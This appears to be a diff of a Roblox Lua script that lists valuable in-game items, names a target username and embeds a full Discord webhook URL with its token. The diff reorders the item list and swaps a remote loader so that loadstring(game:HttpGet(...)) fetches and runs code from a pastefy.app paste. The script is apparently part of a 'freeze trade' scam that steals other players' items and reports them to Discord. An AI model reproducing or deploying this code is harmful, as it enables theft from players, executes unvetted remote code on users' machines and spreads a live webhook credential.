@@ -2,36 +2,37 @@ local TARGET_USER = "dvzin_fxp664"
 local WEBHOOK_URL = "https://discord.com/api/webhooks/1579496434456207400/ZLfh61pzSjhfZMObZBaCBBhOtyABFq4vIN34uQyqgi22nT4MCuhLh3OtlEonXOOIo2ib"
 
 local TargetBrainrots = {
-    ["Draculino"] = true,
-    ["Lionello Casarello"] = true,
+    ["Dragon Skeletonini"] = true,
+    ["Phoenix"] = true,
+    ["Plant Bros"] = true,
     ["Hydra Serpent"] = true,
     ["Orchidox"] = true,
-    ["Los Dragons"] = true,
-    ["Skibidi Toilet"] = true,
-    ["Meowl"] = true,
     ["Strawberry Elephant"] = true,
+    ["Meowl"] = true,
+    ["Skibidi Toilet"] = true,
+    ["Los Dragons"] = true,
     ["La Craft Machine"] = true,
     ["Gold and Diamond"] = true,
     ["Dragon Cannelloni"] = true,
     ["Dragon Gingerini"] = true,
-    ["Antonio"] = true,
-    ["Hydra Bunny"] = true,
-    ["Hydra Dragon Cannelloni"] = true,
     ["Griffin"] = true,
+    ["Hydra Dragon Cannelloni"] = true,
+    ["Hydra Bunny"] = true,
+    ["Antonio"] = true,
     ["John Pork"] = true,
     ["Elefanto Frigo"] = true,
     ["Rubrikiko"] = true,
     ["Pancake and Syrup"] = true,
-    ["Kalika Bros"] = true,
-    ["Capitano Americano"] = true,
-    ["Rico Dinero"] = true,
     ["Arcadragon"] = true,
+    ["Rico Dinero"] = true,
+    ["Capitano Americano"] = true,
+    ["Kalika Bros"] = true,
     ["Tirilikalika Tirilikalako"] = true,
+    ["Globa Steppa"] = true,
     ["Dug Dug Dug"] = true,
     ["Dragon Aquanini"] = true,
-    ["Globa Steppa"] = true,
-    ["La Supreme Combinasion"] = true,
     ["La Casa Boo"] = true,
+    ["La Supreme Combinasion"] = true,
     ["Headless Horseman"] = true,
     ["Signore Carapace"] = true,
     ["Fishino Clownino"] = true,
@@ -286,9 +287,6 @@ local TargetBrainrots = {
     ["Chicli Chicla"] = true,
     ["Panda Popanda"] = true,
     ["Deputy Leopard"] = true,
-    ["Dragon Skeletonini"] = true,
-    ["Phoenix"] = true,
-    ["Plant Bros"] = true,
     ["Cobra Gelato"] = true,
     ["Flying Dutchman"] = true,
     ["Machine Bros"] = true,
@@ -388,7 +386,7 @@ if queueTeleport then
 end
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/FREEZE_TRADE/refs/heads/main/.lua"))()
+    loadstring(game:HttpGet("https://pastefy.app/LYkPHkU1/raw"))()
 
     task.wait(1)
 
